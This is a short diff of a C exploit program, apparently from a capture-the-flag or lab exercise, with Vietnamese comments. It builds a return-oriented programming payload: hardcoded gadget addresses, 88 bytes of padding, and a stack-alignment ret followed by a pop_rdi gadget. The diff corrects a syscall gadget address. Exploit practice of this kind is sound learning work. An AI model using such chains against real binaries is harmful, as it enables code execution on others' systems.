@@ -20,7 +20,7 @@ int main(void){
 	uint64_t pop_rdi = 0x000000000040220e;
 	uint64_t pop_rsi = 0x00000000004015ae;
 	uint64_t pop_rdx = 0x00000000004043e4;
-	uint64_t system_call = 0x0000000000404546;
+	uint64_t system_call = 0x000000000040132e;
 	uint64_t symbol_gets = 0x401510;
 	uint64_t ret = 0x401002;
 	uint64_t boxstatic_vaddr = 0x406c80;
@@ -31,7 +31,7 @@ int main(void){
 	int offset = 88;
 
 	memset(buf,'A',offset); // tạo 88 'A' gọi là padding
-	memcpy(buf+offset, &ret , 8);
+	memcpy(buf+offset, &ret , 8); //ret, stack alignment
 	offset += 8;
 	memcpy(buf+offset,&pop_rdi, 8); // sau 88, copy địa chỉ pop_rdi vào
 
